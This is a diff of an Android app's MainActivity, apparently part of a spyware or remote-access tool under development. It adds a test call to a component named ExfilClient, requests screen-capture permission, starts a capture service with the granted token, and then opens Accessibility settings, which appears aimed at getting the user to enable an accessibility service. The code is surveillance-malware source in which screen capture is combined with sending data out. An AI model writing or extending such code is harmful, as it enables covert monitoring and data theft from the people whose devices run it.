@@ -7,8 +7,8 @@ import android.media.projection.MediaProjectionManager
 import android.os.Build
 import android.os.Bundle
 import android.provider.Settings
+import android.util.Log
 import android.widget.Button
-import android.widget.LinearLayout
 import androidx.appcompat.app.AppCompatActivity
 import androidx.core.app.ActivityCompat
 import androidx.core.content.ContextCompat
@@ -16,30 +16,33 @@ import androidx.core.content.ContextCompat
 class MainActivity : AppCompatActivity() {
     private val REQ_CAPTURE = 1001
     private val REQ_NOTIF = 1002
+    private val TAG = "UjiCobaMain"
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
+        Log.d(TAG, "onCreate started")
 
-        val layout = LinearLayout(this).apply {
-            orientation = LinearLayout.VERTICAL
-            setPadding(48, 48, 48, 48)
-        }
+        try {
+            setContentView(R.layout.activity_main)
+            Log.d(TAG, "setContentView OK")
 
-        val btnCapture = Button(this).apply {
-            text = "Mulai Screen Capture"
-            setOnClickListener { requestCapture() }
-        }
+            findViewById<Button>(R.id.btnTest).setOnClickListener {
+                Log.d(TAG, "btnTest clicked")
+                ExfilClient.send("TEST|ping|from MainActivity")
+            }
 
-        val btnAccessibility = Button(this).apply {
-            text = "Buka Accessibility Settings"
-            setOnClickListener {
+            findViewById<Button>(R.id.btnCapture).setOnClickListener {
+                Log.d(TAG, "btnCapture clicked")
+                requestCapture()
+            }
+
+            findViewById<Button>(R.id.btnAccessibility).setOnClickListener {
+                Log.d(TAG, "btnAccessibility clicked")
                 startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
             }
+        } catch (e: Exception) {
+            Log.e(TAG, "onCreate error", e)
         }
-
-        layout.addView(btnCapture)
-        layout.addView(btnAccessibility)
-        setContentView(layout)
 
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
             if (ContextCompat.checkSelfPermission(this, Manifest.permission.POST_NOTIFICATIONS)
@@ -54,17 +57,23 @@ class MainActivity : AppCompatActivity() {
     }
 
     private fun requestCapture() {
-        val mpm = getSystemService(MEDIA_PROJECTION_SERVICE) as MediaProjectionManager
-        startActivityForResult(mpm.createScreenCaptureIntent(), REQ_CAPTURE)
+        try {
+            val mpm = getSystemService(MEDIA_PROJECTION_SERVICE) as MediaProjectionManager
+            startActivityForResult(mpm.createScreenCaptureIntent(), REQ_CAPTURE)
+        } catch (e: Exception) {
+            Log.e(TAG, "requestCapture error", e)
+        }
     }
 
     override fun onActivityResult(requestCode: Int, resultCode: Int, data: Intent?) {
         super.onActivityResult(requestCode, resultCode, data)
+        Log.d(TAG, "onActivityResult: req=$requestCode res=$resultCode data=${data != null}")
         if (requestCode == REQ_CAPTURE && resultCode == RESULT_OK && data != null) {
             val i = Intent(this, ScreenCaptureService::class.java)
             i.putExtra("code", resultCode)
             i.putExtra("data", data)
             ContextCompat.startForegroundService(this, i)
+            Log.d(TAG, "startForegroundService called")
             startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
         }
     }
